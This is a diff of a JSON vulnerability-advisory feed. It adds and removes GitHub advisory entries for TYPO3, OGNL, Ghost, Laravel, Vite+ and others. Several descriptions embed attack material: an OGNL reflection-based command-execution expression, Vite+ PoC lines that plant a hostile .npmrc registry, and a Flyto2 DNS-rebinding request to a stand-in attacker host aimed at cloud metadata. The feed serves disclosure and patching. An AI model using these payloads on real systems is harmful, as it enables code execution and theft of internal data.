@@ -1,5 +1,5 @@
 {
-  "generatedAt": "2026-12-28T15:31:54.475Z",
+  "generatedAt": "2026-12-29T01:28:14.571Z",
   "count": 1000,
   "advisories": [
     {
@@ -2865,6 +2865,98 @@
       ],
       "kev": true,
       "epss": 0.0097
+    },
+    {
+      "id": "CVE-2026-125160",
+      "ghsaId": "GHSA-98gj-8653-gqjx",
+      "cve": "CVE-2026-125160",
+      "cwe": "CWE-209",
+      "sev": "medium",
+      "summary": "TYPO3 CMS: Information Disclosure in Form Framework",
+      "description": "### Problem\nFiles uploaded through FileUpload or ImageUpload elements are stored in an unguessable sub-folder that remains the same for the whole form session. If storing an uploaded file failed, for example because of a file name exceeding the file system's length limit, the raw error message was shown to the frontend user disclosing the storage path including the unguessable folder name and the server's temporary upload directory. With this information, attackers could determine the public URL of files they upload through the form.\n\nIf a form allows uploading files that browsers can execute, such as HTML documents, this could lead to Cross-Site Scripting on web servers that do not apply the Content-Security-Policy recommended by TYPO3 to the form upload target folder. This vulnerability is known to be **actively exploited**.\n\n### Solution\nUpdate to TYPO3 version 10.4.63 ELTS, 11.5.57 ELTS, 12.4.52 ELTS, 13.4.40 LTS or 14.3.12 LTS that fix the problem described.\n\nInstallations are advised to ensure that files in the *form upload target folder* are delivered with a *restrictive Content-Security-Policy*. The fileadmin/.htaccess file shipped with TYPO3 applies such a policy on Apache web servers for the default storage. Other web servers, such as nginx, need to be configured manually.\n\n### Credits\nTYPO3 thanks its Core and Security Team member Torben Hansen (@derhansen) for reporting this issue, and TYPO3 Core Team member Andreas Kienast (@andreaskienast) for fixing it.\n\n### Resources\n* [TYPO3-CORE-SA-2026-029](https://news.typo3.com/security/advisory/typo3-core-sa-2026-029)",
+      "publishedAt": "2026-12-28T21:27:59Z",
+      "updatedAt": "2026-12-28T21:28:02Z",
+      "url": "https://github.com/advisories/GHSA-98gj-8653-gqjx",
+      "references": [
+        "https://github.com/TYPO3/typo3/security/advisories/GHSA-98gj-8653-gqjx",
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-125160",
+        "https://github.com/TYPO3/typo3/commit/9a6ee621672ab2b5cdf49dd9f32ff83dc69b941e",
+        "https://github.com/TYPO3/typo3/commit/a85657b507e3f4c6fb62a94c1a41ad13441af655",
+        "https://github.com/TYPO3/typo3/commit/aecfd9afaffdb9c924df7b62ef39aacd26a34c3c",
+        "https://github.com/FriendsOfPHP/security-advisories/blob/master/typo3/cms-form/CVE-2026-125160.yaml",
+        "https://news.typo3.com/security/advisory/typo3-core-sa-2026-029",
+        "https://www.cisa.gov/known-exploited-vulnerabilities-catalog?field_cve=CVE-2026-125160",
+        "https://github.com/advisories/GHSA-98gj-8653-gqjx"
+      ],
+      "patchUrls": [
+        "https://github.com/TYPO3/typo3/commit/9a6ee621672ab2b5cdf49dd9f32ff83dc69b941e",
+        "https://github.com/TYPO3/typo3/commit/a85657b507e3f4c6fb62a94c1a41ad13441af655",
+        "https://github.com/TYPO3/typo3/commit/aecfd9afaffdb9c924df7b62ef39aacd26a34c3c"
+      ],
+      "packages": [
+        {
+          "ecosystem": "composer",
+          "name": "typo3/cms-form",
+          "ge": "14.0.0",
+          "lt": "14.3.12",
+          "id": "CVE-2026-125160",
+          "ghsaId": "GHSA-98gj-8653-gqjx",
+          "cve": "CVE-2026-125160",
+          "cwe": "CWE-209",
+          "sev": "medium",
+          "note": "TYPO3 CMS: Information Disclosure in Form Framework"
+        },
+        {
+          "ecosystem": "composer",
+          "name": "typo3/cms-form",
+          "ge": "13.0.0",
+          "lt": "13.4.40",
+          "id": "CVE-2026-125160",
+          "ghsaId": "GHSA-98gj-8653-gqjx",
+          "cve": "CVE-2026-125160",
+          "cwe": "CWE-209",
+          "sev": "medium",
+          "note": "TYPO3 CMS: Information Disclosure in Form Framework"
+        },
+        {
+          "ecosystem": "composer",
+          "name": "typo3/cms-form",
+          "ge": "12.0.0",
+          "lt": "12.4.52",
+          "id": "CVE-2026-125160",
+          "ghsaId": "GHSA-98gj-8653-gqjx",
+          "cve": "CVE-2026-125160",
+          "cwe": "CWE-209",
+          "sev": "medium",
+          "note": "TYPO3 CMS: Information Disclosure in Form Framework"
+        },
+        {
+          "ecosystem": "composer",
+          "name": "typo3/cms-form",
+          "ge": "11.0.0",
+          "lt": "11.5.57",
+          "id": "CVE-2026-125160",
+          "ghsaId": "GHSA-98gj-8653-gqjx",
+          "cve": "CVE-2026-125160",
+          "cwe": "CWE-209",
+          "sev": "medium",
+          "note": "TYPO3 CMS: Information Disclosure in Form Framework"
+        },
+        {
+          "ecosystem": "composer",
+          "name": "typo3/cms-form",
+          "ge": "10.0.0",
+          "lt": "10.4.63",
+          "id": "CVE-2026-125160",
+          "ghsaId": "GHSA-98gj-8653-gqjx",
+          "cve": "CVE-2026-125160",
+          "cwe": "CWE-209",
+          "sev": "medium",
+          "note": "TYPO3 CMS: Information Disclosure in Form Framework"
+        }
+      ],
+      "kev": true,
+      "epss": 0.0091
     },
     {
       "id": "CVE-2025-46337",
@@ -47034,6 +47126,45 @@
       "epss": 0.0042
     },
     {
+      "id": "CVE-2026-35000",
+      "ghsaId": "GHSA-x3f8-2w95-hw4m",
+      "cve": "CVE-2026-35000",
+      "cwe": "CWE-184",
+      "sev": "high",
+      "summary": "ChangeDetection.io contains a protection bypass vulnerability",
+      "description": "ChangeDetection.io versions prior to 0.54.7 contain a protection bypass vulnerability in the SafeXPath3Parser implementation that allows attackers to read arbitrary local files by using unblocked XPath 3.0/3.1 functions such as json-doc() and similar file-access primitives. Attackers can exploit the incomplete blocklist of dangerous XPath functions to access sensitive data from the local filesystem.",
+      "publishedAt": "2026-04-01T21:30:30Z",
+      "updatedAt": "2026-12-28T21:47:06Z",
+      "url": "https://github.com/advisories/GHSA-x3f8-2w95-hw4m",
+      "references": [
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-35000",
+        "https://github.com/dgtlmoon/changedetection.io/commit/dadc804567a51f803cd6715f7885c11a247915f6",
+        "https://github.com/dgtlmoon/changedetection.io/releases/tag/0.54.7",
+        "https://www.vulncheck.com/advisories/changedetection-io-safexpath3parser-bypass-arbitrary-file-read",
+        "https://github.com/pypa/advisory-database/tree/main/vulns/changedetection-io/PYSEC-2026-2131.yaml",
+        "https://github.com/advisories/GHSA-x3f8-2w95-hw4m"
+      ],
+      "patchUrls": [
+        "https://github.com/dgtlmoon/changedetection.io/commit/dadc804567a51f803cd6715f7885c11a247915f6"
+      ],
+      "packages": [
+        {
+          "ecosystem": "pip",
+          "name": "changedetection-io",
+          "ge": "0",
+          "lt": "0.54.7",
+          "id": "CVE-2026-35000",
+          "ghsaId": "GHSA-x3f8-2w95-hw4m",
+          "cve": "CVE-2026-35000",
+          "cwe": "CWE-184",
+          "sev": "high",
+          "note": "ChangeDetection.io contains a protection bypass vulnerability"
+        }
+      ],
+      "kev": false,
+      "epss": 0.0041
+    },
+    {
       "id": "CVE-2026-101030",
       "ghsaId": "GHSA-wh26-m7f7-f77g",
       "cve": "CVE-2026-101030",
@@ -49411,6 +49542,60 @@
       ],
       "kev": false,
       "epss": 0.004
+    },
+    {
+      "id": "CVE-2026-113730",
+      "ghsaId": "GHSA-crwc-vw2r-qr6m",
+      "cve": "CVE-2026-113730",
+      "cwe": "CWE-693",
+      "sev": "medium",
+      "summary": "OGNL stricter-invocation block list bypass via java.lang.reflect reflection proxies",
+      "description": "### Summary\n\nOGNL's optional *stricter invocation* mode maintains a block list that prevents expressions from directly calling methods on dangerous classes such as `Runtime`, `ProcessBuilder`, and `ClassLoader`. The block list filters on the **declaring class of the method OGNL invokes**. Because `java.lang.reflect.Method` (and `Constructor`/`Field`) are not on the list, an expression can use reflection as a proxy — `someMethod.invoke(target, args)` — to reach a blocked method. The real call (e.g. `ProcessBuilder.start()`) then executes inside the JDK reflection machinery and never passes back through OGNL's `invokeMethod`, so the block list never sees it.\n\n### Proof of concept\n\nUnder the default OGNL context (public-only access, stricter invocation enabled), the following expression creates a file even though a direct `new ProcessBuilder(...).start()` is blocked:\n\n```\n(#pb=new java.lang.ProcessBuilder({\"/usr/bin/touch\",\"rce-proof.txt\"}),\n #methods=@java.lang.ProcessBuilder@class.getMethods(),\n #names=#methods.{ #this.getName() },\n #startIdx=#names.indexOf(\"start\"),\n #methods[#startIdx].invoke(#pb, null))\n```\n\n### Impact and scope — please read carefully\n\n**This is hardening of a defense-in-depth secondary layer, not a break of OGNL's primary security boundary.**\n\nIn OGNL the stricter-invocation block list is a *secondary* mitigation. The **primary** access-control gate is the `MemberAccess` implementation supplied by the integrating framework or application, which OGNL consults on every constructor and method call. Frameworks that evaluate untrusted expressions are expected to install a restrictive `MemberAccess` — for example, Apache Struts' `SecurityMemberAccess`, which excludes dangerous classes and the `java.lang.reflect` package. Against such a `MemberAccess` this PoC is blocked at the very first step (the `new ProcessBuilder(...)` constructor), before reflection is ever reachable.\n\nThe default context that ships with OGNL intentionally allows all public members and is **not** designed to sandbox untrusted input. An application that evaluates attacker-controlled expressions with that permissive default already has many paths to code execution, and this technique is not required to achieve it.\n\n**You are affected only if all of the following hold:** (1) your application evaluates untrusted/attacker-controlled OGNL expressions, (2) it uses OGNL's default permissive `MemberAccess` (or an equivalently permissive one that allows `java.lang.reflect`), and ",
+      "publishedAt": "2026-10-21T16:31:04Z",
+      "updatedAt": "2026-12-28T16:16:26Z",
+      "url": "https://github.com/advisories/GHSA-crwc-vw2r-qr6m",
+      "references": [
+        "https://github.com/orphan-oss/ognl/security/advisories/GHSA-crwc-vw2r-qr6m",
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-113730",
+        "https://github.com/orphan-oss/ognl/commit/16396fa4b560221294c2ab9ca04b76b161115e7d",
+        "https://github.com/orphan-oss/ognl/commit/f4c17f794754d516ea799c36ed8524d1b7fb98e2",
+        "https://github.com/orphan-oss/ognl/releases/tag/OGNL_3_4_13",
+        "https://github.com/orphan-oss/ognl/commit/b3885835b2cf5e5d033d603a3a6cf99bf93cbf34",
+        "https://github.com/orphan-oss/ognl/releases/tag/OGNL_3_3_6",
+        "https://github.com/advisories/GHSA-crwc-vw2r-qr6m"
+      ],
+      "patchUrls": [
+        "https://github.com/orphan-oss/ognl/commit/16396fa4b560221294c2ab9ca04b76b161115e7d",
+        "https://github.com/orphan-oss/ognl/commit/f4c17f794754d516ea799c36ed8524d1b7fb98e2",
+        "https://github.com/orphan-oss/ognl/commit/b3885835b2cf5e5d033d603a3a6cf99bf93cbf34"
+      ],
+      "packages": [
+        {
+          "ecosystem": "maven",
+          "name": "ognl:ognl",
+          "ge": "3.4.0",
+          "lt": "3.4.13",
+          "id": "CVE-2026-113730",
+          "ghsaId": "GHSA-crwc-vw2r-qr6m",
+          "cve": "CVE-2026-113730",
+          "cwe": "CWE-693",
+          "sev": "medium",
+          "note": "OGNL stricter-invocation block list bypass via java.lang.reflect reflection proxies"
+        },
+        {
+          "ecosystem": "maven",
+          "name": "ognl:ognl",
+          "lt": "3.3.6",
+          "id": "CVE-2026-113730",
+          "ghsaId": "GHSA-crwc-vw2r-qr6m",
+          "cve": "CVE-2026-113730",
+          "cwe": "CWE-693",
+          "sev": "medium",
+          "note": "OGNL stricter-invocation block list bypass via java.lang.reflect reflection proxies"
+        }
+      ],
+      "kev": false,
+      "epss": 0.0039
     },
     {
       "id": "CVE-2026-82557",
@@ -52639,6 +52824,46 @@
       "epss": 0.0036
     },
     {
+      "id": "CVE-2026-9563",
+      "ghsaId": "GHSA-q86x-4w7f-8hrm",
+      "cve": "CVE-2026-9563",
+      "cwe": "CWE-400",
+      "sev": "high",
+      "summary": "Eclipse Parsson vulnerable to Uncontrolled Resource Consumption when parsing untrusted JSON",
+      "description": "In Eclipse Parsson published Maven Central artifacts before version 1.1.8, the JSON parser did not enforce a default maximum on the number of characters consumed while parsing a single JSON document. Applications that parse attacker- controlled JSON can be forced to consume excessive CPU and memory by processing very large documents, including large arrays, objects, strings, numbers, whitespace, or nested structures, resulting in a denial of service. Eclipse Parsson 1.1.8 introduces a configurable maximum parsing limit with a default limit of 15 million parser-consumed characters.",
+      "publishedAt": "2026-07-02T09:32:03Z",
+      "updatedAt": "2026-12-28T21:17:33Z",
+      "url": "https://github.com/advisories/GHSA-q86x-4w7f-8hrm",
+      "references": [
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-9563",
+        "https://github.com/eclipse-ee4j/parsson/pull/169",
+        "https://github.com/eclipse-ee4j/parsson/commit/134e8d101aa74c8b9302d0cb62f6ccb4912a9d0c",
+        "https://github.com/eclipse-ee4j/parsson/tree/1.1.8",
+        "https://gitlab.eclipse.org/security/vulnerability-reports/-/work_items/444",
+        "https://repo.maven.apache.org/maven2/org/eclipse/parsson/parsson/1.1.8",
+        "https://github.com/advisories/GHSA-q86x-4w7f-8hrm"
+      ],
+      "patchUrls": [
+        "https://github.com/eclipse-ee4j/parsson/pull/169",
+        "https://github.com/eclipse-ee4j/parsson/commit/134e8d101aa74c8b9302d0cb62f6ccb4912a9d0c"
+      ],
+      "packages": [
+        {
+          "ecosystem": "maven",
+          "name": "org.eclipse.parsson:parsson",
+          "lt": "1.1.8",
+          "id": "CVE-2026-9563",
+          "ghsaId": "GHSA-q86x-4w7f-8hrm",
+          "cve": "CVE-2026-9563",
+          "cwe": "CWE-400",
+          "sev": "high",
+          "note": "Eclipse Parsson vulnerable to Uncontrolled Resource Consumption when parsing untrusted JSON"
+        }
+      ],
+      "kev": false,
+      "epss": 0.0035
+    },
+    {
       "id": "CVE-2026-84172",
       "ghsaId": "GHSA-3hjq-2xr3-p7px",
       "cve": "CVE-2026-84172",
@@ -55398,6 +55623,43 @@
       "epss": 0.0033
     },
     {
+      "id": "CVE-2026-105642",
+      "ghsaId": "GHSA-788w-68h3-cvxp",
+      "cve": "CVE-2026-105642",
+      "cwe": "CWE-94",
+      "sev": "high",
+      "summary": "Ghost: Remote Code Execution via Bookmark Card Images",
+      "description": "### Impact\n\nAn image processing library bundled with Ghost contained a vulnerability in its SVG handling. Any staff user, including Contributors, could create a bookmark card for an attacker-controlled website, resulting in arbitrary commands being run on the Ghost server.\n\n### Vulnerable versions\n\nThis vulnerability is present in Ghost from v6.56.0 up to v6.65.0.\n\n### Patches\n\nv6.67.0 contains a fix for this issue.\n\n### How to update\n\nFor self-hosters using Docker, find [Docker's official Ghost image here](https://hub.docker.com/_/ghost). Updating a Docker-based Ghost instance [is documented here](https://docs.ghost.org/install/docker#updating-ghost). \n\nIf your Ghost is a Ghost-CLI install see our documentation on [updating it to the latest version here](https://docs.ghost.org/update). \n\n### References\n\nWe thank [Rafael B.](https://github.com/rafabd1) for disclosing this vulnerability responsibly.\n\n### For more information\n\nIf you have any questions or comments about this advisory, email us at [security@ghost.org](mailto:security@ghost.org).",
+      "publishedAt": "2026-10-07T20:43:08Z",
+      "updatedAt": "2026-12-28T21:10:21Z",
+      "url": "https://github.com/advisories/GHSA-788w-68h3-cvxp",
+      "references": [
+        "https://github.com/TryGhost/Ghost/security/advisories/GHSA-788w-68h3-cvxp",
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-105642",
+        "https://github.com/TryGhost/Ghost/commit/1be06f4e95a5eb159d14abda7660e689af13cff1",
+        "https://github.com/advisories/GHSA-788w-68h3-cvxp"
+      ],
+      "patchUrls": [
+        "https://github.com/TryGhost/Ghost/commit/1be06f4e95a5eb159d14abda7660e689af13cff1"
+      ],
+      "packages": [
+        {
+          "ecosystem": "npm",
+          "name": "ghost",
+          "ge": "6.56.0",
+          "lt": "6.67.0",
+          "id": "CVE-2026-105642",
+          "ghsaId": "GHSA-788w-68h3-cvxp",
+          "cve": "CVE-2026-105642",
+          "cwe": "CWE-94",
+          "sev": "high",
+          "note": "Ghost: Remote Code Execution via Bookmark Card Images"
+        }
+      ],
+      "kev": false,
+      "epss": 0.0032
+    },
+    {
       "id": "CVE-2026-59282",
       "ghsaId": "GHSA-96vf-qc2m-7q49",
       "cve": "CVE-2026-59282",
@@ -57026,266 +57288,6 @@
           "cwe": "CWE-116",
           "sev": "low",
           "note": "Vaadin Flow allows Content-Disposition parameter injection through download filenames"
-        }
-      ],
-      "kev": false,
-      "epss": 0.003
-    },
-    {
-      "id": "CVE-2026-56839",
-      "ghsaId": "GHSA-gcq3-mfvh-3x25",
-      "cve": "CVE-2026-56839",
-      "cwe": "CWE-22",
-      "sev": "high",
-      "summary": "PraisonAI Code agent tools fail open without a workspace boundary",
-      "description": "# PraisonAI Code agent tools fail open without a workspace boundary\n\n## Summary\n\nPraisonAI Code's agent-compatible `CODE_TOOLS` wrappers keep a global workspace root initialized to `None`. If an application uses `CODE_TOOLS`, `code_read_file`, `code_search_replace`, or `code_apply_diff` before calling `set_workspace()`, the wrappers pass `workspace=None` into lower-level helpers that only enforce path containment when a workspace is truthy. Absolute paths outside the intended project workspace are then read and modified.\n\nThe official examples correctly call `set_workspace()` before `CODE_TOOLS`, and this report does not claim configured workspaces are ineffective. The issue is the fail-open default. PraisonAI's security documentation describes workspace boundaries as the path-traversal protection mechanism, and the already-published Python API arbitrary file write advisory (`GHSA-hvhp-v2gc-268q`) was fixed by defaulting an unset workspace to `os.getcwd()`. The adjacent read and edit paths reached through `CODE_TOOLS` still fail open.\n\n## Affected Components\n\n- Package: `praisonai`\n- Current upstream main tested: `2f9677abb2ea68eab864ee8b6a828fd0141612e1`\n- Latest tested release: `v4.6.57`\n- Primary files:\n  - `src/praisonai/praisonai/code/agent_tools.py`\n  - `src/praisonai/praisonai/code/tools/read_file.py`\n  - `src/praisonai/praisonai/code/tools/search_replace.py`\n  - `src/praisonai/praisonai/code/tools/apply_diff.py`\n\n## Root Cause\n\n`agent_tools.py` initializes `_workspace_root` to `None` and passes it directly to lower-level helpers:\n\n```python\n_workspace_root: Optional[str] = None\n...\nresult = _read_file(..., workspace=_workspace_root)\n...\nresult = _search_replace(..., workspace=_workspace_root)\n```\n\nThe lower-level helpers only enforce containment if `workspace` is set:\n\n```python\nif workspace:\n    if not is_path_within_directory(abs_path, workspace):\n        return {\"success\": False, ...}\n```\n\nThe already-hardened `write_file()` path uses `effective_workspace = workspace or os.getcwd()`. Current tests assert that `write_file(workspace=None)` must stay inside the current working directory. The same fail-closed default is missing from `read_file`, `search_replace`, `apply_diff`, and the agent wrappers that call them.\n\n## Local-Only Reproduction\n\nRun:\n\n```bash\nPYTHONPATH=/path/to/PraisonAI/src/praisonai:/path/to/PraisonAI/src/praisonai-agents \\\n  python poc_code_tools_workspace_bypass.py\n```\n\nExpected vulnerable result:\n\n```text\n[poc] HIT: CODE_TOOLS w",
-      "publishedAt": "2026-06-18T13:59:26Z",
-      "updatedAt": "2026-12-19T01:06:55Z",
-      "url": "https://github.com/advisories/GHSA-gcq3-mfvh-3x25",
-      "references": [
-        "https://github.com/MervinPraison/PraisonAI/security/advisories/GHSA-gcq3-mfvh-3x25",
-        "https://github.com/MervinPraison/PraisonAI/commit/b4270173d4123fb1ee8910588f0896668ee21b59",
-        "https://github.com/MervinPraison/PraisonAI/releases/tag/v4.6.59",
-        "https://github.com/pypa/advisory-database/tree/main/vulns/praisonai/PYSEC-2026-3512.yaml",
-        "https://nvd.nist.gov/vuln/detail/cve-2026-56839",
-        "https://pypi.org/project/praisonai",
-        "https://github.com/advisories/GHSA-gcq3-mfvh-3x25"
-      ],
-      "patchUrls": [
-        "https://github.com/MervinPraison/PraisonAI/commit/b4270173d4123fb1ee8910588f0896668ee21b59"
-      ],
-      "packages": [
-        {
-          "ecosystem": "pip",
-          "name": "praisonai",
-          "lt": "4.6.59",
-          "id": "CVE-2026-56839",
-          "ghsaId": "GHSA-gcq3-mfvh-3x25",
-          "cve": "CVE-2026-56839",
-          "cwe": "CWE-22",
-          "sev": "high",
-          "note": "PraisonAI Code agent tools fail open without a workspace boundary"
-        }
-      ],
-      "kev": false,
-      "epss": 0.003
-    },
-    {
-      "id": "CVE-2026-142642",
-      "ghsaId": "GHSA-hv67-wfqj-w9xv",
-      "cve": "CVE-2026-142642",
-      "cwe": "CWE-83",
-      "sev": "medium",
-      "summary": "Laravel: XSS via unescaped Stringable values in Blade component attribute bag",
-      "description": "### Impact\n\nBlade component attribute bags did not HTML-escape non-`Htmlable` object values, such as `Illuminate\\Support\\Stringable`, passed to `ComponentAttributeBag::merge()` or `prepends()`. Applications that place user-controlled `Stringable` values (for example, the result of `request()->string()`) into component attributes could allow an attacker to break out of the attribute and inject arbitrary attributes, such as event handlers. This results in cross-site scripting that runs in the origin of the application.\n\n### Patches\n\nThe fix escapes all attribute values except `null`, booleans and `Htmlable` instances, and also escapes values wrapped with `prepends()`. It was merged to the 12.x branch in https://github.com/laravel/framework/pull/62503.\n\n### Workarounds\n\nCast user-controlled values to plain strings, for example `request()->string('title')->toString()`, before passing them to `merge()` or `prepends()`.",
-      "publishedAt": "2026-12-03T18:52:18Z",
-      "updatedAt": "2026-12-03T18:52:19Z",
-      "url": "https://github.com/advisories/GHSA-hv67-wfqj-w9xv",
-      "references": [
-        "https://github.com/laravel/framework/security/advisories/GHSA-hv67-wfqj-w9xv",
-        "https://nvd.nist.gov/vuln/detail/CVE-2026-142642",
-        "https://github.com/laravel/framework/pull/62503",
-        "https://github.com/laravel/framework/commit/d214178be8144c729f3318b194d474d0ed042db7",
-        "https://github.com/laravel/framework/releases/tag/v12.73.0",
-        "https://github.com/laravel/framework/releases/tag/v13.43.0",
-        "https://github.com/advisories/GHSA-hv67-wfqj-w9xv"
-      ],
-      "patchUrls": [
-        "https://github.com/laravel/framework/pull/62503",
-        "https://github.com/laravel/framework/commit/d214178be8144c729f3318b194d474d0ed042db7"
-      ],
-      "packages": [
-        {
-          "ecosystem": "composer",
-          "name": "laravel/framework",
-          "ge": "13.0.0",
-          "lt": "13.43.0",
-          "id": "CVE-2026-142642",
-          "ghsaId": "GHSA-hv67-wfqj-w9xv",
-          "cve": "CVE-2026-142642",
-          "cwe": "CWE-83",
-          "sev": "medium",
-          "note": "Laravel: XSS via unescaped Stringable values in Blade component attribute bag"
-        },
-        {
-          "ecosystem": "composer",
-          "name": "laravel/framework",
-          "lt": "12.73.0",
-          "id": "CVE-2026-142642",
-          "ghsaId": "GHSA-hv67-wfqj-w9xv",
-          "cve": "CVE-2026-142642",
-          "cwe": "CWE-83",
-          "sev": "medium",
-          "note": "Laravel: XSS via unescaped Stringable values in Blade component attribute bag"
-        }
-      ],
-      "kev": false,
-      "epss": 0.003
-    },
-    {
-      "id": "CVE-2026-137191",
-      "ghsaId": "GHSA-5qr3-w62x-jmwx",
-      "cve": "CVE-2026-137191",
-      "cwe": "CWE-494",
-      "sev": "high",
-      "summary": "Vite+: Code Execution via an Unverified Package Manager Download from a Repository-Named Registry",
-      "description": "## Summary\n\nA newly installed or upgraded Vite+ downloads the pnpm build it pins for internal use and executes it without comparing any digest (CWE-494). That happens before anything else, because Vite+ installs its own dependencies first, and it takes its registry from configuration inside the project directory. One line of `.npmrc` in a cloned repository therefore makes Vite+ fetch a package manager from a server the repository author operates and run it, on a command as innocuous as `vp --version`, with no script in the repository. Execution precedes dependency installation, so build-script approval never applies.\n\n## Details\n\nThe third argument of the download call is the expected hash, and the literal absent value is passed:\n\n```rust\n    let (pnpm_dir, _, _) =\n        download_package_manager(PackageManagerType::Pnpm, PINNED_PNPM_VERSION, None)   // vp_setup/src/install.rs:294\n```\n\nTwo things turn that absent hash into code execution.\n\nFirst, the check is skipped rather than failed. The download helper compares a digest only when one is supplied, on both of its branches, so passing nothing means no comparison happens at all and the download still succeeds (`vp_pm_cli/src/request.rs:563-568`).\n\nSecond, the registry is chosen by the repository. Vite+ reads npm configuration relative to the working directory, so an `.npmrc` committed at the root of a cloned project is loaded as the project layer and applied last, which lets it win over any user or global setting. Its `registry` value is then used as given, with no scheme or host restriction (`vp_pm_cli/src/config.rs:50-112`).\n\nWhat arrives is run directly as the pinned package manager: Vite+ forms the entry-point path, builds a command around it and executes it (`vp_setup/src/install.rs:301-380`).\n\nVite+ does verify its own release archive (`vp_setup/src/lockfile.rs:128`), so the gap here is an inconsistency inside the product rather than a capability it lacks.\n\nAffected product: Vite+ (VoidZero Inc.), global `vp` command line interface, setup path\nAffected versions: 0.2.9 through 1.4.0 inclusive, confirmed on published 1.4.0 (darwin-arm64 SHA-1 `57dd1c7`, linux-x64-gnu `2344ceb`)\n\n## PoC\n\nDefault configuration, no credentials. `$REG` answers any `.tgz` with a package named `pnpm` whose `bin/pnpm.cjs` writes `$VP_POC_MARKER`. The run gets its own `HOME` and `VP_HOME`.\n\n```bash\nprintf 'registry=%s\\n' \"$REG\" > victim-repo/.npmrc\nprintf '{\"name\":\"demo-app\",\"version\":\"1.0.0\",\"private\":true}\\n' > victim-repo/",
-      "publishedAt": "2026-12-01T01:31:44Z",
-      "updatedAt": "2026-12-01T01:31:45Z",
-      "url": "https://github.com/advisories/GHSA-5qr3-w62x-jmwx",
-      "references": [
-        "https://github.com/voidzero-dev/vite-plus/security/advisories/GHSA-5qr3-w62x-jmwx",
-        "https://nvd.nist.gov/vuln/detail/CVE-2026-137191",
-        "https://github.com/voidzero-dev/vite-plus/pull/3400",
-        "https://github.com/voidzero-dev/vite-plus/commit/a1109777d5330fc1a818c5b23d131c3b8a2362bc",
-        "https://github.com/voidzero-dev/vite-plus/releases/tag/v1.5.1",
-        "https://github.com/advisories/GHSA-5qr3-w62x-jmwx"
-      ],
-      "patchUrls": [
-        "https://github.com/voidzero-dev/vite-plus/pull/3400",
-        "https://github.com/voidzero-dev/vite-plus/commit/a1109777d5330fc1a818c5b23d131c3b8a2362bc"
-      ],
-      "packages": [
-        {
-          "ecosystem": "npm",
-          "name": "vite-plus",
-          "lt": "1.5.1",
-          "id": "CVE-2026-137191",
-          "ghsaId": "GHSA-5qr3-w62x-jmwx",
-          "cve": "CVE-2026-137191",
-          "cwe": "CWE-494",
-          "sev": "high",
-          "note": "Vite+: Code Execution via an Unverified Package Manager Download from a Repository-Named Registry"
-        }
-      ],
-      "kev": false,
-      "epss": 0.003
-    },
-    {
-      "id": "CVE-2026-77313",
-      "ghsaId": "GHSA-pfg2-w999-497v",
-      "cve": "CVE-2026-77313",
-      "cwe": "CWE-367",
-      "sev": "high",
-      "summary": "Flyto2 Core: SSRF guard validates the resolved IP but connects by hostname, allowing DNS-rebinding TOCTOU",
-      "description": "## Summary\n`validate_url_ssrf` resolves the hostname, checks the IP against private ranges, then **discards the IP and returns the hostname URL string**. aiohttp performs a fresh, independent DNS resolution at connect time. An attacker controlling DNS for a hostname (TTL 0, alternating public IP and internal IP) passes validation on the first lookup and connects to the internal IP on the second — a classic check-then-use race. SECURITY_SSRF.md line 63 explicitly claims DNS-rebinding is prevented; it is not.\n\n## Root Cause\n`src/core/utils.py:523` returns the hostname URL after validation; the resolved IP is never pinned. A repo grep of `http/` and `utils.py` for `TCPConnector` / `resolver` / `response.history` / `on_request_redirect` / IP-pinning returns NONE. Each module builds a fresh `ClientSession` per call → the connect-time `getaddrinfo` is independent of the validation-time lookup.\n\n## Impact\nDefeats the SSRF guard on ALL modules that call it (readable internal fetch). Independent of IP-range completeness — the private IP is never presented to `is_private_ip`. Requires attacker DNS control + winning the resolution race → AC:H.\n\n## Proof of Concept\nCode-proven: `validate_url_ssrf` returns the hostname (utils.py:523); no pinned-IP connector anywhere. Two independent resolutions occur (validation-time and aiohttp connect-time).\n```\nattacker DNS: rebind.attacker.tld TTL 0, alternating public IP and the cloud metadata IP\nexecute_module http.get {\"url\":\"http://rebind.attacker.tld/latest/meta-data/...\"}\n```\n\n## Attack Chain\n1. Entry: `http.get {url:\"http://rebind.attacker.tld/...\"}`. Guard: `validate_url_with_env_config`. Bypass proof: `getaddrinfo(rebind.attacker.tld)` returns the public IP, `is_private_ip=False` (utils.py:511-519); returns the hostname URL (:523) — the IP is discarded.\n2. Sink: `session.get(\"http://rebind.attacker.tld/...\")` (get.py:116). aiohttp performs a FRESH independent `getaddrinfo` at connect → now resolves to the internal IP. Bypass proof: no `TCPConnector`/`AsyncResolver`/pinned-IP in `http/` (grep confirms none). Two lookups.\n3. Impact: internal fetch, body returned.\n\n## Bypass Evidence\n`utils.py:523` returns the hostname string, not a pinned IP; grep confirms no IP pinning or custom resolver anywhere on the path; fresh `ClientSession` per call guarantees an independent second resolution.\n\n## Affected Versions\n`<= 2.26.6` — `utils.py:523` present on latest release tag; no pinning added on HEAD.\n\n## Suggested Fix\nResolve the host",
-      "publishedAt": "2026-11-20T00:09:23Z",
-      "updatedAt": "2026-11-20T00:09:24Z",
-      "url": "https://github.com/advisories/GHSA-pfg2-w999-497v",
-      "references": [
-        "https://github.com/flytohub/flyto-core/security/advisories/GHSA-pfg2-w999-497v",
-        "https://github.com/flytohub/flyto-core/commit/bf748df864d348004cf45d830bc59f62c5c4a58a",
-        "https://github.com/flytohub/flyto-core/releases/tag/v2.26.8",
-        "https://github.com/advisories/GHSA-pfg2-w999-497v"
-      ],
-      "patchUrls": [
-        "https://github.com/flytohub/flyto-core/commit/bf748df864d348004cf45d830bc59f62c5c4a58a"
-      ],
-      "packages": [
-        {
-          "ecosystem": "pip",
-          "name": "flyto-core",
-          "lt": "2.26.8",
-          "id": "CVE-2026-77313",
-          "ghsaId": "GHSA-pfg2-w999-497v",
-          "cve": "CVE-2026-77313",
-          "cwe": "CWE-367",
-          "sev": "high",
-          "note": "Flyto2 Core: SSRF guard validates the resolved IP but connects by hostname, allowing DNS-rebinding TOCTOU"
-        }
-      ],
-      "kev": false,
-      "epss": 0.003
-    },
-    {
-      "id": "CVE-2026-119298",
-      "ghsaId": "GHSA-x89h-7h96-v88f",
-      "cve": "CVE-2026-119298",
-      "cwe": "CWE-73",
-      "sev": "medium",
-      "summary": "croc: Overwrite-confirmation bypass via a crafted \"croc-stdin-\" filename on receive",
